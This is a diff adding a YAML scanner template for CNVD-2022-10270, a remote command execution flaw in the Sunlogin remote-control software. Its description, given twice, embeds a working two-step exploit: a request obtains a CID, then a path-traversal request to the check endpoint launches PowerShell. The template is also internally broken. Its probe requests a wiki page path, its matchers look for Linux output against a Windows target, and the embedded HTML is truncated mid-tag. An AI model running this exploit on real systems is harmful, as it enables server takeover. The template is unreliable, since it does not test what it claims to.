@@ -1,0 +1,132 @@
+Id:
+VulnIde: 'vuln-Tss-13434'
+Name: 'CNVD-2022-10270_向日葵 check 远程命令执行漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/wiki/serverapp/%E5%90%91%E6%97%A5%E8%91%B5/%E5%90%91%E6%97%A5%E8%91%B5%20check%20%E8%BF%9C%E7%A8%8B%E5%91%BD%E4%BB%A4%E6%89%A7%E8%A1%8C%E6%BC%8F%E6%B4%9E%20CNVD-2022-10270.html'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】CNVD-2022-10270_向日葵 check 远程命令执行漏洞
+  
+  【复现要点（语料节选）】
+  %3Cbr%3ECNVD-2022-10270_向日葵 check 远程命令执行漏洞%3Cbr%3E%3Cbr%3E
+   %3Cbr%3E%3Cbr%3E%3Cpre class="brush:bash;toolbar:false"%3Eid: CNVD-2022-10270
+  info:
+   name: 向日葵 check 远程命令执行漏洞
+   author: zan8in
+   severity: critical
+   description: |
+   向日葵通过发送特定的请求获取CID后，可调用 check接口实现远程命令执行，导致服务器权限被获取
+   body="Verification failure"
+   reference:
+   - http://wiki.peiqi.tech/wiki/serverapp/%E5%90%91%E6%97%A5%E8%91%B5/%E5%90%91%E6%97%A5%E8%91%B5%20check%20%E8%BF%9C%E7%A8%8B%E5%91%BD%E4%BB%A4%E6%89%A7%E8%A1%8C%E6%BC%8F%E6%B4%9E%20CNVD-2022-10270.html
+  rules:
+   r0:
+   request:
+   method: GET
+   path: /cgi-bin/rpc?action=verify-haras
+   expression: response.status == 200 && response.body.bcontains(b'"verify_string"')
+   output:
+   search: '"\"verify_string\":\"(?P%3Ccid%3E.+?)\"".bsubmatch(response.body)'
+   cid: search["cid"]
+   r1:
+   request:
+   method: GET
+   path: /check?cmd=ping..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2Fwindows%2Fsystem32%2FWindowsPowerShell%2Fv1.0%2Fpowershell.exe+ipconfig
+   headers:
+   Cookie: "CID={{cid}}"
+   expression: response.status == 200 && response.body.bcontains(b'Windows IP')
+  expression: r0() && r1()%3C/pre%3E%3Cbr%3E%3Cbr%3E%3Cp style="line-height: 20px;"%3E
+   %3Cimg style="vertical-align: middle; margin-right: 2
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-26146）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=126146
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: CNVD-2022-10270_向日葵 check 远程命令执行漏洞
+    Description: |
+      【语料描述】CNVD-2022-10270_向日葵 check 远程命令执行漏洞
+      
+      【复现要点（语料节选）】
+      %3Cbr%3ECNVD-2022-10270_向日葵 check 远程命令执行漏洞%3Cbr%3E%3Cbr%3E
+       %3Cbr%3E%3Cbr%3E%3Cpre class="brush:bash;toolbar:false"%3Eid: CNVD-2022-10270
+      info:
+       name: 向日葵 check 远程命令执行漏洞
+       author: zan8in
+       severity: critical
+       description: |
+       向日葵通过发送特定的请求获取CID后，可调用 check接口实现远程命令执行，导致服务器权限被获取
+       body="Verification failure"
+       reference:
+       - http://wiki.peiqi.tech/wiki/serverapp/%E5%90%91%E6%97%A5%E8%91%B5/%E5%90%91%E6%97%A5%E8%91%B5%20check%20%E8%BF%9C%E7%A8%8B%E5%91%BD%E4%BB%A4%E6%89%A7%E8%A1%8C%E6%BC%8F%E6%B4%9E%20CNVD-2022-10270.html
+      rules:
+       r0:
+       request:
+       method: GET
+       path: /cgi-bin/rpc?action=verify-haras
+       expression: response.status == 200 && response.body.bcontains(b'"verify_string"')
+       output:
+       search: '"\"verify_string\":\"(?P%3Ccid%3E.+?)\"".bsubmatch(response.body)'
+       cid: search["cid"]
+       r1:
+       request:
+       method: GET
+       path: /check?cmd=ping..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2Fwindows%2Fsystem32%2FWindowsPowerShell%2Fv1.0%2Fpowershell.exe+ipconfig
+       headers:
+       Cookie: "CID={{cid}}"
+       expression: response.status == 200 && response.body.bcontains(b'Windows IP')
+      expression: r0() && r1()%3C/pre%3E%3Cbr%3E%3Cbr%3E%3Cp style="line-height: 20px;"%3E
+       %3Cimg style="vertical-align: middle; margin-right: 2
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-26146）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-26146)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-26146). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
